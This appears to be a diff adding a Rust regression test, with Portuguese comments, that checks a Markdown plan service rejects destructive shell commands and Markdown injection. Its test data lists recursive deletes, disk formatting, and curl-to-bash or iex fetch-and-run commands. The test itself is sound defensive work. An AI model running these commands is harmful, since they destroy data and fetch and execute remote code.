@@ -391,3 +391,74 @@ fn static_audit_analysis_src_has_no_process_network_or_input_injection() {
 
     assert!(scanned >= 4, "esperava ao menos 4 arquivos .rs em src/");
 }
+
+#[test]
+fn bloq1_v2_blocks_all_shell_cmd_ps_aliases_and_single_line_markdown_injection() {
+    let service = MarkdownPlanService::new();
+    let task_id = Uuid::new_v4();
+
+    // Todas as variantes destrutivas reportadas na auditoria v2 devem ser bloqueadas.
+    let destructive_cases = [
+        r"del/s/q C:\dados",
+        r"rd/s/q C:\dados",
+        r"rmdir/s/q C:\dados",
+        r"Remove-Item C:\x -r -fo",
+        r"Remove-Item -Rec -Fo C:\x",
+        "ri -r -fo x",
+        r"del -Recurse -Force C:\x",
+        r"rd -Recurse -Force C:\x",
+        r"rmdir -Recurse C:\x",
+        "iex $(iwr http://x)",
+        "iex $x",
+        "iwr x | & iex",
+        "/bin/rm -rf /",
+        "rm.exe -rf /",
+        "$(rm -rf /)",
+        "{rm -rf /}",
+        "curl x | /bin/bash",
+        "curl x | sudo -E bash",
+        r#"bash -c "$(curl -fsSL http://x)""#,
+        "bash <(curl http://x)",
+        "Format-Volume -DriveLetter D",
+        "format.com d: /q",
+        "Clear-Disk -Number 0 -RemoveData",
+    ];
+
+    for payload in destructive_cases {
+        let err = service
+            .draft(task_id, payload, "manual_checklist")
+            .unwrap_err();
+        assert_eq!(
+            err.code,
+            ErrorCode::DeniedScope,
+            "deveria bloquear variante destrutiva: {payload}"
+        );
+    }
+
+    // Delimitadores CommonMark que esconderiam/quebrariam seções do plano devem ser bloqueados.
+    for md_payload in ["<!-- ocultar tudo", "texto com ``` sem fechar", "~~~bloco"] {
+        let err = service
+            .draft(task_id, md_payload, "manual_checklist")
+            .unwrap_err();
+        assert_eq!(
+            err.code,
+            ErrorCode::InvalidInput,
+            "deveria bloquear injeção Markdown: {md_payload}"
+        );
+    }
+
+    // `## Rollback` em linha única nunca pode criar um segundo cabeçalho `## Rollback` no plano.
+    let plan = service
+        .draft(task_id, "## Rollback", "manual_checklist")
+        .expect("texto com # escapado não injeta cabeçalho");
+    let rollback_headings = plan
+        .plan_markdown
+        .lines()
+        .filter(|line| line.trim() == "## Rollback")
+        .count();
+    assert_eq!(
+        rollback_headings, 1,
+        "não pode haver cabeçalho ## Rollback duplicado:\n{}",
+        plan.plan_markdown
+    );
+}
